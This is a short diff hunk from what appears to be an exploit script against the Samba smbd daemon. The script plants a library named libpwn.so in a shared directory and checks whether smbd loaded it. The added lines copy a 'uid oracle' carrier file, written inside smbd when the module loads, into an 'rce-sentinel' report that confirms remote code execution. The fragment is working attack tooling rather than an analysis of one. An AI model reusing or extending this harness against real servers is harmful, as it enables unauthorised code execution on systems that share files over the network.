@@ -969,6 +969,9 @@ cp /bin/libpwn.so /scratch/share/libpwn.sek
 # run 128: init returned 0 (loader accepted) but the uid record is absent -
 # the module's own errno channel rides the report instead of the spent
 # smbd decision line
+# the module's carrier file (written at dlopen time inside smbd); the
+# arm appends its content to the report - the uid oracle itself
+head -c 30 /scratch/p6-loaded-uid.txt 2>/dev/null >> /scratch/rce-sentinel
 printf 'M:%s ' "$(head -c 26 /scratch/p6-mod.txt 2>/dev/null)" >> /scratch/rce-sentinel
 sleep 60
 """
